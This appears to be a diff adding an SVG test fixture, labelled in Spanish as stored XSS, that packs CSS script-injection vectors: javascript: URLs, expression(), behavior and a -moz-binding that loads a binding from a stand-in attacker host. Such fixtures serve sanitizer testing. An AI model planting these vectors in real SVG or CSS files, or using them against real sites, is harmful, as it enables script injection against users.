@@ -1,0 +1,8 @@
+<!-- XSS almacenado: CSS que intenta ejecutar código con javascript:, expression, behavior y -moz-binding -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<style>rect { background: url("javascript:alert(1)") } circle { width: expression(alert(1)) }</style>
+<style>g { behavior: url(#ataque); -moz-binding: url("https://atacante.ejemplo/x.xml#x") }</style>
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<circle r="2" style="fill: url(javascript:alert(1))"/>
+<circle r="3" style="width: expression(alert(1))"/>
+</svg>
